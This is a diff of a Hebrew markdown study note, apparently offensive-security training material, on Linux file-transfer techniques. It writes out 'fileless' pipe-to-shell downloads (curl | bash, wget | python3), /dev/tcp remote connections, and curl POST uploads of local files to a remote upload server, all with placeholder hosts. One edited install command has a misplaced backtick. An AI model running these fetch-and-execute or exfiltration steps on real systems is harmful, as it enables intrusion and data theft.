@@ -71,7 +71,7 @@ FTP: העלאת קבצים לשרת FTP באמצעות PowerShell או לקוח 
 
 ![image](https://github.com/user-attachments/assets/2f985e6d-7f0a-407a-9b9c-53571decba59)
 
-שיטות להעברת קבצים בלינוקס
+## שיטות להעברת קבצים בלינוקס
 לינוקס היא מערכת הפעלה גמישה המציעה מגוון כלים להעברת קבצים. הבנת שיטות אלו חיונית לתוקפים ולמגנים כאחד, על מנת לבצע ולחסום מתקפות מתוחכמות.
 
 מדוע העברת קבצים כה חשובה בתקיפות סייבר?
@@ -86,38 +86,58 @@ Base64:
 קידוד הקובץ למחרוזת base64.
 העתקת המחרוזת והדבקתה בטרמינל המערכת המותקפת.
 פענוח המחרוזת בחזרה לקובץ המקורי.
+
 wget ו-curl:
-wget <כתובת_הקובץ>
-curl -o <שם_הקובץ_המקומי> <כתובת_הקובץ>
-מתקפות "חסרות קבצים":
+
+`wget <כתובת_הקובץ>`
+
+`curl -o <שם_הקובץ_המקומי> <כתובת_הקובץ>`
+
+* מתקפות "חסרות קבצים":
+
 שימוש ב-pipe (|) להרצת הקובץ שהורד ישירות בזיכרון, ללא שמירתו בדיסק.
-curl <כתובת_סקריפט> | bash
-wget -qO- <כתובת_סקריפט> | python3
-Bash (/dev/tcp):
-יצירת חיבור לשרת מרוחק: exec 3<>/dev/tcp/<כתובת_IP>/<פורט>
-שליחת בקשת HTTP: echo -e "GET /<שם_הקובץ> HTTP/1.1\n\n">&3
-הדפסת התגובה: cat <&3
-SCP:
-הורדת קבצים משרת מרוחק:scp <שם_משתמש>@<כתובת_IP_מרוחקת>:/נתיב/לקובץ/מרוחק .
-העלאת קבצים:
+
+`curl <כתובת_סקריפט> | bash`
+
+`wget -qO- <כתובת_סקריפט> | python3`
+
+* Bash (/dev/tcp):
+יצירת חיבור לשרת מרוחק: `exec 3<>/dev/tcp/<כתובת_IP>/<פורט>`
+
+שליחת בקשת HTTP:  `echo -e "GET /<שם_הקובץ> HTTP/1.1\n\n">&3`
+
+הדפסת התגובה:  `cat <&3`
+
+* SCP: 
+
+הורדת קבצים משרת מרוחק:`scp <שם_משתמש>@<כתובת_IP_מרוחקת>:/נתיב/לקובץ/מרוחק` .
+
+## העלאת קבצים:
 
 העלאה דרך שרת אינטרנט:
-התקנת uploadserver: pip3 install uploadserver
+
+התקנת uploadserver: ` pip3 install uploadserve`r
 הפעלת שרת:
-HTTP: python3 -m uploadserver
+HTTP: ` python3 -m uploadserver`
+
 HTTPS:
-יצירת תעודה: openssl req -x509 -out server.pem -keyout server.pem -newkey rsa:2048 -nodes -sha256 -subj '/CN=server'
-הפעלת שרת: sudo python3 -m uploadserver 443 --server-certificate ~/server.pem
-העלאת קבצים: curl -X POST https://<כתובת_IP>/upload -F 'files=@/נתיב/לקובץ/מקומי' --insecure
+
+יצירת תעודה: ` openssl req -x509 -out server.pem -keyout server.pem -newkey rsa:2048 -nodes -sha256 -subj '/CN=server'`
+הפעלת שרת: ` sudo python3 -m uploadserver 443 --server-certificate ~/server.pem`
+העלאת קבצים: ` curl -X POST https://<כתובת_IP>/upload -F 'files=@/נתיב/לקובץ/מקומי' --insecure`
+
 שרתי אינטרנט מובנים:
-Python3: python3 -m http.server
-Python2: python2.7 -m SimpleHTTPServer
-PHP: php -S 0.0.0.0:8000
-Ruby: ruby -run -ehttpd . -p8000
-הורדה מהשרת: wget http://<כתובת_IP>:<פורט>/<שם_הקובץ>
+
+Python3: ` python3 -m http.server`
+Python2: ` python2.7 -m SimpleHTTPServer`
+PHP: ` php -S 0.0.0.0:8000`
+Ruby: ` ruby -run -ehttpd . -p8000`
+הורדה מהשרת:  `wget http://<כתובת_IP>:<פורט>/<שם_הקובץ>`
 SCP:
-העלאת קבצים לשרת מרוחק:scp /נתיב/לקובץ/מקומי <שם_משתמש>@<כתובת_IP_מרוחקת>:/נתיב/מרוחק
-נקודות חשובות:
+העלאת קבצים לשרת מרוחק:`scp /נתיב/לקובץ/מקומי <שם_משתמש>@<כתובת_IP_מרוחקת>:/נתיב/מרוחק`
+
+
+* נקודות חשובות:
 
 מתקפות "חסרות קבצים" מאפשרות לתוקפים לעקוף הגנות אבטחה מסורתיות.
 בחירת השיטה המתאימה להעברת קבצים תלויה בסוג הגישה למערכת ובמגבלות הרשת.
